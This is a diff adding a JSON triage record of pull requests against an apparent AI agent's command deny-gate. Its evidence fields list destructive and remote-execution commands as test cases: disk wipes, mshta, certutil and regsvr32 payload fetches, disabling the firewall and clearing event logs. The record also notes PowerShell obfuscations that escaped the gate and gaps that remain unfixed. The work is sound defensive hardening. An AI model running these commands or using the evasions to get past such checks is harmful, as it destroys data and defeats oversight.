@@ -1,0 +1,29 @@
+{
+ "items": [
+  {"id": "pr-1303", "cid": "C10-006", "finding_valid": "valid", "disposition": "confirmed-fixed",
+   "evidence": "Before: windows_deny('& (gcm Remove-Item) C:\\\\x'), '& (Get-Command -Name Remove-Item) C:\\\\x', 'pwsh -Command \"& (Get-Command Remove-Item) C:\\\\x\"' -> False. Fixed by adding _PS_LOOKUP_CALL to the expanded Windows reading in src/freefall/safety/gate.py and join_lookup_calls in clients/brain/gate/src/deny.rs (pypatterns PS_LOOKUP_CALL); now denied. The PR's variable heuristic ('remove-...& $c') was NOT taken: it also denies ordinary 'Set-Location x; & $exe'; the '$c = ...; & $c' data-flow case stays a known gap. tests/test_safety_tasks_capture.py, tests/test_gate_parity_fixture.py, cargo test -p freefall-gate pass. Windows runtime verification pending.",
+   "fix_commit": "13311754"},
+  {"id": "pr-1694", "cid": "C10-006", "finding_valid": "valid", "disposition": "confirmed-fixed",
+   "evidence": "Plain concatenation ('& (\\'Remove\\'+\\'-Item\\')', '&(\\'Stop\\'+\\'-Process\\')', '& (\"invoke-express\"+\"ion\")') was already denied locally by _PS_BUILT_CALL (gate.py ~line 699). Residual the PR claims to cover: a backtick escape in a double-quoted piece ('& (\"Re`move\"+\"-Item\") x') was allowed; now _PS_STRING accepts backticks and the join drops them (Python and Rust). The PR's '& (\\'Rem\\'\\'ove\\'+\\'-Item\\')' case is invalid: in PowerShell 'Rem''ove' is the string Rem'ove, so it does not run Remove-Item (the PR regex splits it wrongly). Same tests as #1303.",
+   "fix_commit": "13311754"},
+  {"id": "pr-402", "cid": "C10-025", "finding_valid": "valid", "disposition": "confirmed-unfixed",
+   "evidence": "Confirmed locally: SafetyGate(platform='linux') has no Linux text rules; DENY_TEXT does not match 'pkexec bash', 'su -', 'systemctl poweroff', 'reboot', 'shutdown now', 'kill -9 -1', 'chmod -R 777 /', 'wipefs -a /dev/sda' (they go to the risk check; sudo is denied). Not fixed here: the PR adds a ~120-line Python-only tokenizing linux_deny module with no Rust gate port (pending_rust.json entries), plus Linux Ctrl+Alt+Del/Backspace confirm combos; deny-vs-ask for power-off commands is a policy choice. Needs a dedicated change with a Rust port; at minimum pkexec/doas/run0/su as sudo equivalents.",
+   "fix_commit": ""},
+  {"id": "pr-997", "cid": "C10-026", "finding_valid": "valid", "disposition": "confirmed-fixed",
+   "evidence": "Before: windows_deny('mshta http://x/x.hta'), 'certutil -urlcache -split -f URL a.exe', 'regsvr32 /s /n /u /i:URL scrobj.dll', 'netsh advfirewall set allprofiles state off', 'wevtutil cl Security' -> False. Upstream arms applied as-is to WINDOWS_DENY_TEXT (gate.py) and pypatterns.rs; 46 PR texts added to the parity fixture, no existing verdict changed. tests/test_gate_windows_remote_exec.py (incl. type-cap timing), test_gate_parity_fixture.py, test_safety_tasks_capture.py, cargo test -p freefall-gate pass. Windows runtime verification pending.",
+   "fix_commit": "0c4daf17"},
+  {"id": "pr-2289", "cid": "C10-027", "finding_valid": "valid", "disposition": "inapplicable-to-fork",
+   "evidence": "The gate logic is host-dependent (act/keys.py maps delete->forwarddelete only when the brain runs on win32), but the fork's clients refuse any non-loopback brain (clients/core/src/transport.rs:54 'the brain must be on this machine (loopback)'), and tests/conftest.py enforces that a client's gate reads key names like a brain on its own OS. A Windows client talking to a macOS/Linux brain is only possible through an unsupported loopback forward (e.g. WSL); in that setup executor key names are also wrong (the PR itself leaves that out). Reopen if cross-OS brains become supported.",
+   "fix_commit": ""}
+ ],
+ "commits": [
+  {"sha": "13311754", "cids": ["C10-006"], "upstream_refs": ["#1303", "#1694"],
+   "user_symptom": "On a Windows client, typed text like '& (gcm Remove-Item) C:\\\\x' or '& (\"Re`move\"+\"-Item\") x' escaped the hard deny and could run with confirmations off.",
+   "tests_run": "tests/test_safety_tasks_capture.py, tests/test_gate_parity_fixture.py; cargo test -p freefall-gate",
+   "fail_before_pass_after": true, "pending_verification": "Windows runtime verification pending"},
+  {"sha": "0c4daf17", "cids": ["C10-026"], "upstream_refs": ["#997"],
+   "user_symptom": "On a Windows client, 'mshta URL', 'regsvr32 /i:URL', 'certutil -urlcache', firewall-off and event-log/backup wipe commands escaped the hard deny and could run with confirmations off.",
+   "tests_run": "tests/test_gate_windows_remote_exec.py, tests/test_gate_parity_fixture.py, tests/test_safety_tasks_capture.py; cargo test -p freefall-gate",
+   "fail_before_pass_after": true, "pending_verification": "Windows runtime verification pending"}
+ ]
+}
